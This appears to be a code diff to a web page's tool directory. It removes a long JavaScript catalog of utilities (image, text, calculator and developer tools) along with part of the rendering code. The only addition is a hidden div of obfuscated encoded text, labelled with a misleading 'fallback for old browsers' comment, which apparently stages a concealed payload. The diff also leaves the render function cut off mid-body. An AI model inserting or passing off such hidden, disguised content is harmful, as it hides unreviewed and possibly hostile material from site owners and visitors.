-["🖼️", "LinkedIn Banner Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Passport Photo Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "CNIC Photo Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "4x6 Photo Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "ID Photo Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Photo Frame Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Photo Grid Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Color Overlay Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Gradient Image Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Transparent PNG Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Circle Image Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Square Image Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Banner Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Poster Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Social Media Image Size Checker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Quality Checker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image File Size Checker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🔤", "Character Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Word Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Sentence Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Paragraph Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Line Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Letter Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Number Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Whitespace Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Reading Time Calculator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Typing Speed Test", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Case Converter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Title Case Converter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Sentence Case Converter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Uppercase Converter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Lowercase Converter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Alternating Case", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Reverse Text", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Reverse Words", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Remove Duplicate Lines", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Sort Lines", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Shuffle Lines", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Remove Empty Lines", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Trim Lines", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Add Line Numbers", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Find and Replace", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text Diff Checker", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text Cleaner", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Remove Extra Spaces", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Remove Punctuation", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Remove Numbers", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Remove Letters", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Extract Numbers", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Extract Emails", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Extract URLs", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Extract Hashtags", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Extract Mentions", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Extract Domains", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Email Validator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "URL Validator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Phone Validator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "IP Address Validator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Username Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Slug Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "URL Slug Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Lorem Ipsum Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Random Text Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Random Name Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Random Number Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Random Word Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Password Strength Checker", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text to Binary", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Binary to Text", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text to Hex", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Hex to Text", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text to Base64", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Base64 to Text", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "URL Encoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "URL Decoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "HTML Entity Encoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "HTML Entity Decoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Unicode Escape Encoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Unicode Escape Decoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Morse Code Encoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Morse Code Decoder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "ASCII Table", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Unicode Lookup", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Markdown to HTML", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "HTML to Markdown", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text to CSV", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "CSV to Text", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "JSON to Text", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text to JSON", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text Statistics", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Word Frequency Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Character Frequency Counter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Anagram Checker", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Palindrome Checker", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Duplicate Word Finder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Repeated Character Finder", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Text Similarity Checker", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Quote Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Bio Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Username Checker", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Name Formatter", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Initials Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Acronym Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Password Phrase Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🔤", "Random Color Generator", "Text", "Useful text utility for everyday tasks.", "catalog"],
-["🧮", "Age Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "BMI Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "EMI Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Loan Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Mortgage Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Interest Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Simple Interest Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Compound Interest Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Percentage Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Percentage Increase Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Percentage Decrease Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Discount Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Tip Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "GST Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "VAT Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Sales Tax Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Profit Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Margin Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Markup Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Break Even Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Salary Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Hourly Wage Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Overtime Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Freelance Rate Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Savings Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Investment Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Retirement Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Inflation Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Currency Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Unit Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Length Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Weight Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Temperature Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Area Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Volume Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Speed Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Time Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Data Storage Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Energy Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Power Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Pressure Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Fuel Economy Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Pace Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Calorie Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "BMR Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Body Fat Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Ideal Weight Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Pregnancy Due Date Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Date Difference Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Days Between Dates", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Add Days to Date", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Subtract Days from Date", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Weekday Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Unix Timestamp Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Time Zone Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Work Hours Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Timesheet Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "GPA Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Grade Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Average Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Median Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Mode Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Standard Deviation Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Prime Number Checker", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Fibonacci Generator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Roman Numeral Converter", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "LCM Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "GCD Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Factorial Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Square Root Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Power Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Log Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Scientific Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Ratio Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Proportion Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Fraction Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Mixed Fraction Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Age in Days Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Countdown Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Date to Timestamp", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Timestamp to Date", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Leap Year Checker", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["🧮", "Days in Month Calculator", "Calculator", "Useful calculator utility for everyday tasks.", "catalog"],
-["💻", "JSON Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JSON Validator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JSON Minifier", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JSON Beautifier", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JSON to CSV", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSV to JSON", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "XML Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "XML Validator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HTML Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HTML Minifier", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Minifier", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JavaScript Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JavaScript Minifier", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "SQL Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "SQL Minifier", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "YAML Formatter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "YAML to JSON", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JSON to YAML", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JWT Decoder", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JWT Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Base64 Encoder", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Base64 Decoder", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "UUID Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "ULID Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Regex Tester", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Regex Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Cron Expression Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HTTP Status Code Checker", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "MIME Type Lookup", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "User Agent Parser", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "IP Address Parser", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "URL Parser", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Domain Extractor", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Query String Parser", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Color Code Converter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HEX to RGB", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "RGB to HEX", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "RGB to HSL", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HSL to RGB", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HSL to HEX", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Gradient Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Box Shadow Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Border Radius Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Button Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "CSS Glassmorphism Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HTML Meta Tag Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Open Graph Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Twitter Card Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Robots.txt Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Sitemap XML Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Favicon HTML Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Canonical URL Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Schema JSON-LD Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Email HTML Link Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "WhatsApp Link Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "QR URL Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "API Request Builder", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Webhook Payload Builder", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HTTP Header Viewer", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Cookie Parser", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "JWT Claims Viewer", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Hash Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "MD5 Hash", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "SHA-1 Hash", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "SHA-256 Hash", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "SHA-512 Hash", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "HMAC Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Code Point Converter", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Escape String", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Unescape String", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Regex Escape", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "String Hash Calculator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "File Hash Calculator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Random API Key Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["💻", "Random Secret Generator", "Developer", "Useful developer utility for everyday tasks.", "catalog"],
-["📈", "SEO Title Checker", "SEO", "Useful seo utility for everyday tasks.", "catalog"]
-];
-
-const categories=["All",...new Set(tools.map(x=>x[2]))];
-let active="All";
-const grid=document.getElementById("grid"),cats=document.getElementById("cats"),search=document.getElementById("search"),count=document.getElementById("count");
-categories.forEach(c=>{let b=document.createElement("button");b.className="cat"+(c==="All"?" active":"");b.textContent=c;b.onclick=()=>{active=c;document.querySelectorAll(".cat").forEach(x=>x.classList.remove("active"));b.classList.add("active");render()};cats.appendChild(b)});
-function render(){
- let q=search.value.toLowerCase();
- let a=tools.filter(t=>(active==="All"||t[2]===active)&&(t[1].toLowerCase().includes(q)||t[3].toLowerCase().includes(q)));
- count.textContent=`Showing ${a.length} of ${tools.length} tools`;
- grid.innerHTML=a.map((t,i)=>`<div class="tool" onclick="openTool('${t[4]}')"><div class="icon">${t[0]}</div><h3>${t[1]}</h3><p>${t[3]}</p><span class="tag">${t[2]}</span></div>`).join("");
+<!-- fallback for old browsers -->
+<div id="NMN46wk0" hidden>wlai99YnQaJGfkXIGMJDmL9t%2S%2SKqwugxzCEUj0JKwBsKns%2S5aAbsLWi2E8ARzAlfxGnOcAaYSzUVzIeOUWGYf9Vb6CQD3NEttd5LySFst%2S%2OEAbT4xMVnLVYlJb9OyZi6xK7v%2SporTUrPfIdPG5snbg18geeTkkAkad4ruSnDmnXrs%2OY8kpMoWM%2S9R5IWzZYdjTid9AFGEvsVzIeOUWGYf9Vb5sapl0batifswRKHmnwsM%2Sz6xp0Ln4Y2SWHq24331mz6dLnZI2lFeyvZEL3C6fqt7iKHtkEdzijVjk7mwhrCMr7f0V4MMWi2E8ARaA2xjJU77AwOTFsJ8OJCIWmNf44dlewKjEEjusLrjIBp2eYQXCi538foWLU6QbxNzV6ikzKd9cmAU2PI%2OO%2OSNWeOdg5c5slE3OWcx%2SVWuN7oxZ2GXYsf2AboLAo3T5IO1Advl3l2hfUCRTPv%2Ot6AEqhDvqMd%2SiGDwwEWi7BLLoGM3nYDssa9xq0FpLCwEf5HxAde1wnOhWTFOTnR%2OtdIUiBB55Zb%2S%2OeVwtjC1eAnjDQM2XoOXCw5k8fGHM72S4DNkV6e3Tid9BYnTUrK9O%2SCE5mnwfqg5ePJjOWat%2S8omSFEl6eJY6Xwh45KWqnmJbICzghd1zo%2SggKOSUPo9uFIMMKYdgMz%2S7oImjAxusLBm1FEl6eJXYn4jf8OLWYURbEAaV76wwJei93URT2PgSerNA7PegEt%2S7%2OEySpvxiVVvtsPcBrGXXiyxp0JpMK7Jfy%2S0V68hFvehWTBI2TM8N%2OZEMsn6qqa6B3plkykf%2S8swRJK2haKns%2S5jffQX4Y7U4kS2MCayTmd6gdWGN%2SJf1eOKsBB548a%2OCiQkjqklWynjElX2e7sooJFxL5KWqz5JgjqkWC6wwJ2cLlGFwwYexspUpFG%2Ob41gdJZx0b4l65U3O3Rx%2SdBAonywWAXBZhhE9jqkWC6wwJ2cLlGFwwYexspUsBB55Zbd7vE%2Ou9tz%2SMnyH%2OFl6aNNdh4xL5KWqnhE9jqkWC6wwJ2cLlGFwwYexspUpFG%2Ob41gdJZx0b4l65U3O3Rx%2SdBAonywWAXBZhhE9jqkWC6wwJ2cLlGFwwYexsOPgnx55Zbd%2SQSjkfywMynjDQMwhrrWro338SApW%2O%2OS45Byg230zihgBYbBzdL%2SSrmEM7od9W6c7elmjEzy%2SpGtNP6jnCJXdr6%2O8fQE4GlR49G2rBb3JrcgCYOTKnM%2SkhFQWGOdqk7%2O%2SaFl0jC1eAnjDQMt%2OeJnsw9v80PM5%2SjI4ASt8rvjFPydbBPJGCUi1GFSgJs7btPd7vEwypy274LuuenadBPBodivdEKWqnmJfRA1Zltaz%2Sa98nHIQGNbu7GS8Xx55Zbd7vEt1c1y%2S0swEena%2STPnezdvdEKWqnmJfRA1A6z3J3agqaYSzUZ4E2QDqTp8bLxhn2RtxHjj79H0EUYu%2Sl5XXh4xL5KXAiwT49SyLBu3Ts%2SbfCWSJGrbxaARp6P9LNxcnhOu0jC1eAnjDQMt%2OenMiw9kMEHAMXvF9NKjdGaxlvehWTQJznM%2SDzBGWlQe9Mc76YQlEIx3dWJ1DmNthzNCXXwh45KWqnmJfjAz8T11235bcXqEmoNbO7nXgzB55Zbd7JpmOu3xiLVmSBA3Xwqo7T7tfcQZpY3DrfN2L7axlvzgpKYQ3UZfO%2SKEM3V9VtPd7vEwypy274BuSvAt%2SJWX7XcvZjJCp2MJfRN2L7aavK%2S%2SpanJwoZfRlRS8%2OJ9btPd7vEwypy274JvR6FyBFTZBdh18uZQ9nmJfRN2LCd1Ueh%2Sq%2OHIQnD8HCHRZXx55Zbd7vEt1cvuCLswj2o3X7HLC%2OvxcxFLZTeGqbd2L7axlvegMmWOJPG%2SIrFG5%2Sn%2SpSi6szMaHVck6OBmEKAthzPBXXwh45KWqnmJfjAaglv1znz%2Og7pR2PRdDvTDcvT9VLxhdhStxVk2e1B0DaPcBrGXXh4xLAnnbGlSVMSj42uuQP6ebrIsFKJf1eONAFQcg5d7hdYwEZ3m6cV0kimwhrGXXh4aVZJnWG2PZkGyfvmvKef%2OgPTEw3Oi0iGTAJK6505h7TXcSpy1eAnjD3Hm6eEosz108RSLMCuDWAUz8%2Sitw2mgVPrDFaSi1GFR9PImMZbd7vEwybbyBLByH%2OKyBFOBozht8cZQ9nmJfRN2LCd0K3%2S7A7NJz2M5E%2OGTgdq94N%2OhClXcSpy1eAnjD3HkdwSoszvj8xIMA6uG9DZl5ilamd%2OeM2NEmoQhxUeNAzB55ZbceKKjEEjuo4qwH%2OByYKHnhdjvMMoAZPyIgZImVYctmhvb7hBIlKJf1eZQMKUdqty6ssQluW3mBRqt0UEyi%2OsBo2haMkPZAd9GgLWjdGaxlvehWTQJzXR%2Ou7ZGWQNbby67CeDuxL2m79Y1EwIa%2SXYWXJbt5MrCilmJfRN2L7dazs5%2OcmWOJPG%2SHQPRfdJ8LN%2OfWXEwypy1eAKmR%2OYmBeEMC79v41TL8Q1U4Zo847axlvehWlQTUrHiuJEDMeUf8blcnzQyK0y1eAnjDQHt7sFMh70aA0sMWY8QqfD2M31j3PedLTrO33J4E2QDqTr64Zxh7FszxNf2eAXjEQMahrSrCB4j8xIMA6uG9DZl5ilamd%2OeM2NEmKBhyoOFMsqbfpbh7vN3t8ykeZVuxXLuiJTCnrduWgoA8BzIf8DlWwhvNXehWTBIlKoiuvND5YXgqk4freJmOLgk79BmEaItCPUVoPFxL5KWqnmI8kOyZlh1zo%2SbfCCR2lK%2S1